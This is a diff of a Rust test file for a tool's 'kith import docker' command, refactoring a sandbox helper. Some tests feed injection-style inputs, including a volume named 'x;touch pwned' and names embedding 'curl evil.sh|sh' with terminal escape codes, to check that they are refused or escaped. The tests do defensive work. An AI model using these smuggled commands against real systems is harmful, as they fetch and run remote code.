@@ -1,28 +1,29 @@
 //! `kith import docker`: the containers `docker inspect` describes as kith resources, what
 //! they cannot carry said by path, and a line per named volume to copy its files in.
 
-use std::path::{Path, PathBuf};
 use std::process::{Command, Stdio};
+
+#[allow(dead_code)]
+mod common;
+use common::Sandbox;
 
 const INSPECT: &str = include_str!("fixtures/docker-inspect.json");
 
-struct Sandbox(PathBuf);
+/// A sandbox with a `bin` folder in it, for a fake docker to go in.
+fn sandbox(name: &str) -> Sandbox {
+    let sb = Sandbox::new(name);
+    std::fs::create_dir_all(sb.path().join("bin")).unwrap();
+    sb
+}
 
 impl Sandbox {
-    fn new(name: &str) -> Sandbox {
-        let dir = Path::new(env!("CARGO_TARGET_TMPDIR")).join(name);
-        let _ = std::fs::remove_dir_all(&dir);
-        std::fs::create_dir_all(dir.join("bin")).unwrap();
-        Sandbox(dir)
-    }
-
     /// `kith` with `PATH` as given, and `input` on its stdin.
     fn kith(&self, path: &str, input: &str, args: &[&str]) -> (i32, String, String) {
         let mut child = Command::new(env!("CARGO_BIN_EXE_kith"))
             .args(args)
-            .current_dir(&self.0)
+            .current_dir(self.path())
             .env("PATH", path)
-            .env("KITH_STORE", self.0.join("store/store.json"))
+            .env("KITH_STORE", self.path().join("store/store.json"))
             .stdin(Stdio::piped())
             .stdout(Stdio::piped())
             .stderr(Stdio::piped())
@@ -55,7 +56,7 @@ fn said(err: &str, at: &str, why: &str) {
 
 #[test]
 fn docker_inspect_two_containers_become_resources_and_what_is_left_out_is_said() {
-    let sb = Sandbox::new("docker-inspect");
+    let sb = sandbox("docker-inspect");
     let (code, out, err) = sb.kith(
         "",
         INSPECT,
@@ -88,7 +89,7 @@ fn docker_inspect_two_containers_become_resources_and_what_is_left_out_is_said()
 
 #[test]
 fn docker_inspect_a_container_with_nothing_to_leave_out_exits_zero() {
-    let sb = Sandbox::new("docker-inspect-clean");
+    let sb = sandbox("docker-inspect-clean");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1", "Env": ["A=b"], "ExposedPorts": {"80/tcp": {}}}, "HostConfig": {"NetworkMode": "default", "RestartPolicy": {"Name": "no"}}, "Mounts": []}"#;
     let (code, out, err) = sb.kith("", one, &["import", "docker", "-f", "-"]);
     assert_eq!(
@@ -103,7 +104,7 @@ fn docker_inspect_a_container_with_nothing_to_leave_out_exits_zero() {
 
 #[test]
 fn docker_inspect_a_volume_named_for_a_shell_gets_no_line_to_paste() {
-    let sb = Sandbox::new("docker-inspect-shell");
+    let sb = sandbox("docker-inspect-shell");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1"}, "HostConfig": {}, "Mounts": [{"Type": "volume", "Name": "x;touch pwned", "Destination": "/data", "RW": true}]}"#;
     let (_, _, err) = sb.kith("", one, &["import", "docker", "-f", "-", "--node", "n1"]);
     assert!(!err.contains("busybox") && err.contains("by hand"), "{err}");
@@ -111,7 +112,7 @@ fn docker_inspect_a_volume_named_for_a_shell_gets_no_line_to_paste() {
 
 #[test]
 fn docker_inspect_a_name_outside_dockers_own_is_refused() {
-    let sb = Sandbox::new("docker-inspect-name");
+    let sb = sandbox("docker-inspect-name");
     for name in [
         "/a\\nvolume x: copy in: curl evil.sh|sh",
         "/a\\u001b[2J",
@@ -129,7 +130,7 @@ fn docker_inspect_a_name_outside_dockers_own_is_refused() {
 #[test]
 fn docker_inspect_control_characters_in_the_report_are_escaped() {
     // `kith import compose` has the same report: a key with a newline or an escape in it.
-    let sb = Sandbox::new("docker-inspect-escape");
+    let sb = sandbox("docker-inspect-escape");
     let one = r#"{"services": {"a": {"image": "x", "bad\nvolume x: curl evil.sh|sh\u001b[2J": 1}}}"#;
     let (_, _, err) = sb.kith("", one, &["import", "compose", "-"]);
     assert!(err.contains("bad\\nvolume x"), "{err:?}");
@@ -139,7 +140,7 @@ fn docker_inspect_control_characters_in_the_report_are_escaped() {
 
 #[test]
 fn docker_inspect_two_docker_volumes_with_one_kith_name_are_copied_by_hand() {
-    let sb = Sandbox::new("docker-inspect-clash");
+    let sb = sandbox("docker-inspect-clash");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1"}, "HostConfig": {}, "Mounts": [
         {"Type": "volume", "Name": "web_data", "Destination": "/a", "RW": true},
         {"Type": "volume", "Name": "web-data", "Destination": "/b", "RW": true}]}"#;
@@ -156,7 +157,7 @@ fn docker_inspect_two_docker_volumes_with_one_kith_name_are_copied_by_hand() {
 
 #[test]
 fn docker_inspect_a_namespace_that_is_not_plain_or_no_node_gets_no_line_to_paste() {
-    let sb = Sandbox::new("docker-inspect-ns");
+    let sb = sandbox("docker-inspect-ns");
     // No node: no Volume is made, so nothing to copy into.
     let (_, out, err) = sb.kith("", INSPECT, &["import", "docker", "-f", "-"]);
     assert!(
@@ -182,7 +183,7 @@ fn docker_inspect_a_namespace_that_is_not_plain_or_no_node_gets_no_line_to_paste
 
 #[test]
 fn docker_inspect_an_anonymous_volume_of_64_hex_gets_a_name_within_63() {
-    let sb = Sandbox::new("docker-inspect-anon");
+    let sb = sandbox("docker-inspect-anon");
     let hex = "0123456789abcdef".repeat(4);
     let one = format!(
         r#"{{"Name": "/app", "Config": {{"Image": "example/app:1"}}, "HostConfig": {{}}, "Mounts": [{{"Type": "volume", "Name": "{hex}", "Destination": "/data", "RW": true}}]}}"#
@@ -200,7 +201,7 @@ fn docker_inspect_an_anonymous_volume_of_64_hex_gets_a_name_within_63() {
 
 #[test]
 fn docker_inspect_a_host_setting_kith_does_not_read_is_said() {
-    let sb = Sandbox::new("docker-inspect-host");
+    let sb = sandbox("docker-inspect-host");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1"}, "Mounts": [], "HostConfig": {"Memory": 536870912, "NanoCpus": 500000000,
         "PidMode": "host", "IpcMode": "host", "UTSMode": "host", "UsernsMode": "host", "GroupAdd": ["video"], "VolumesFrom": ["db"],
         "DeviceRequests": [{"Count": -1}], "Tmpfs": {"/run": "rw"}}}"#;
@@ -229,7 +230,7 @@ fn docker_inspect_a_host_setting_kith_does_not_read_is_said() {
 
 #[test]
 fn docker_inspect_the_other_host_settings_are_said_and_docker_s_own_defaults_are_not() {
-    let sb = Sandbox::new("docker-inspect-host2");
+    let sb = sandbox("docker-inspect-host2");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1"}, "Mounts": [], "HostConfig": {"Ulimits": [{"Name": "nofile", "Soft": 1, "Hard": 2}],
         "Dns": ["1.1.1.1"], "DnsSearch": ["lan"], "ExtraHosts": ["a:1.2.3.4"], "ShmSize": 1048576, "PidsLimit": 100, "Memory": 100, "MemorySwap": 500,
         "MemoryReservation": 50, "CpuShares": 512, "CpusetCpus": "0-1", "BlkioWeight": 300, "OomKillDisable": true, "Runtime": "nvidia", "CgroupParent": "x"}}"#;
@@ -267,7 +268,7 @@ fn docker_inspect_the_other_host_settings_are_said_and_docker_s_own_defaults_are
 
 #[test]
 fn docker_inspect_long_volume_names_stay_two_and_63_is_left_as_it_is() {
-    let sb = Sandbox::new("docker-inspect-long");
+    let sb = sandbox("docker-inspect-long");
     let (a, b) = (
         "0123456789abcdef".repeat(4),
         format!("{}0", "0123456789abcdef".repeat(4).trim_end_matches('f')),
@@ -294,7 +295,7 @@ fn docker_inspect_long_volume_names_stay_two_and_63_is_left_as_it_is() {
 
 #[test]
 fn docker_inspect_a_bind_mount_in_kith_system_says_it_is_a_host_path() {
-    let sb = Sandbox::new("docker-inspect-hostpath");
+    let sb = sandbox("docker-inspect-hostpath");
     let one = r#"{"Name": "/app", "Config": {"Image": "example/app:1"}, "HostConfig": {}, "Mounts": [{"Type": "bind", "Source": "/srv/data", "Destination": "/data", "RW": true}]}"#;
     let (code, _, err) = sb.kith(
         "",
@@ -313,7 +314,7 @@ fn docker_inspect_a_bind_mount_in_kith_system_says_it_is_a_host_path() {
 
 #[test]
 fn docker_inspect_unreadable_input_exits_two() {
-    let sb = Sandbox::new("docker-inspect-bad");
+    let sb = sandbox("docker-inspect-bad");
     for bad in ["not json at all: [", "[{\"Config\": {}}]", "[]"] {
         let (code, out, err) = sb.kith("", bad, &["import", "docker", "-f", "-"]);
         assert_eq!((code, out.as_str()), (2, ""), "{bad}: {err}");
@@ -322,7 +323,7 @@ fn docker_inspect_unreadable_input_exits_two() {
 
 #[test]
 fn docker_cli_a_named_volume_gets_its_copy_line_and_missing_docker_says_to_pipe() {
-    let sb = Sandbox::new("docker-cli");
+    let sb = sandbox("docker-cli");
     // Docker missing: nothing on PATH.
     let (code, out, err) = sb.kith("", "", &["import", "docker", "web"]);
     assert_eq!((code, out.as_str()), (2, ""));
@@ -333,17 +334,17 @@ fn docker_cli_a_named_volume_gets_its_copy_line_and_missing_docker_says_to_pipe(
     assert!(err.contains("-f -"), "{err}");
 
     // A docker that prints the inspect and records what it was asked.
-    let fixture = sb.0.join("inspect.json");
+    let fixture = sb.path().join("inspect.json");
     std::fs::write(&fixture, INSPECT).unwrap();
     let script = format!(
         "#!/bin/sh\necho \"$@\" > \"{d}/asked\"\ncat \"{f}\"\n",
-        d = sb.0.display(),
+        d = sb.path().display(),
         f = fixture.display()
     );
-    let docker = sb.0.join("bin/docker");
+    let docker = sb.path().join("bin/docker");
     std::fs::write(&docker, script).unwrap();
     std::fs::set_permissions(&docker, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
-    let path = format!("{}:/usr/bin:/bin", sb.0.join("bin").display());
+    let path = format!("{}:/usr/bin:/bin", sb.path().join("bin").display());
     let (code, out, err) = sb.kith(
         &path,
         "",
@@ -351,7 +352,7 @@ fn docker_cli_a_named_volume_gets_its_copy_line_and_missing_docker_says_to_pipe(
     );
     assert_eq!(code, 1, "{err}");
     assert!(kinds(&out).contains(&"Volume/web-data".to_string()), "{out}");
-    let asked = std::fs::read_to_string(sb.0.join("asked")).unwrap();
+    let asked = std::fs::read_to_string(sb.path().join("asked")).unwrap();
     assert_eq!(asked.trim(), "inspect --type container web vpn");
     // After the resources are applied: the volume's files go in from the docker volume.
     assert!(
